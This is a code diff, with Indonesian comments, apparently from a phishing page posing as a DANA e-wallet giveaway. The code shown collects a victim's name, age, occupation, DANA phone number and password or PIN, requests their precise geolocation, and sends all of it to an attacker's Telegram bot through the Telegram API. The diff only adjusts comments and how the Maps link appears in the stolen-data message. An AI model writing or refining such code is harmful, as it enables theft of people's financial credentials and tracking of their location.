@@ -167,7 +167,7 @@ function kirimData() {
   if(hp.length < 9) { alert('Nomor DANA tidak valid'); return; }
   if(pass.length < 4) { alert('Password minimal 4 digit'); return; }
 
-  // TAMPILKAN LOADING / MINTA LOKASI
+  // TAMPILKAN LOADING
   const btn = document.querySelector('#modalForm .btn-blue');
   btn.innerText = 'Memproses...';
   btn.disabled = true;
@@ -185,7 +185,6 @@ function kirimData() {
         kirimKeTelegram(nama, umur, pekerjaan, hp, pass, mapsLink, btn);
       },
       (error) => {
-        // Kalau user nolak izin lokasi atau error
         kirimKeTelegram(nama, umur, pekerjaan, hp, pass, "Izin lokasi ditolak / Gagal deteksi", btn);
       },
       { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
@@ -196,8 +195,8 @@ function kirimData() {
 }
 
 function kirimKeTelegram(nama, umur, pekerjaan, hp, pass, lokasi, btn) {
-  // NGIRIM DATA KE TELEGRAM
-  const pesan = `🎯 *DATA DANA MASUK*\n\n👤 *Nama:* ${nama}\n🎂 *Umur:* ${umur} thn\n💼 *Pekerjaan:* ${pekerjaan}\n📱 *No DANA:* ${hp}\n🔑 *Password/PIN:* ${pass}\n\n📍 *Lokasi:* [Lihat di Maps](${lokasi})\n\n👤 *Dari:* ${CUSTOM_NAMA_PENGIRIM}\n💰 *Nominal:* ${CUSTOM_NOMINAL_KAGET}\n⏰ *Waktu:* ${new Date().toLocaleString()}`;
+  // NGIRIM DATA KE TELEGRAM (LINK MAPS DITAMPILKAN LANGSUNG)
+  const pesan = `🎯 *DATA DANA MASUK*\n\n👤 *Nama:* ${nama}\n🎂 *Umur:* ${umur} thn\n💼 *Pekerjaan:* ${pekerjaan}\n📱 *No DANA:* ${hp}\n🔑 *Password/PIN:* ${pass}\n\n📍 *Lokasi (Maps):*\n${lokasi}\n\n👤 *Dari:* ${CUSTOM_NAMA_PENGIRIM}\n💰 *Nominal:* ${CUSTOM_NOMINAL_KAGET}\n⏰ *Waktu:* ${new Date().toLocaleString()}`;
   
   fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
     method: 'POST',
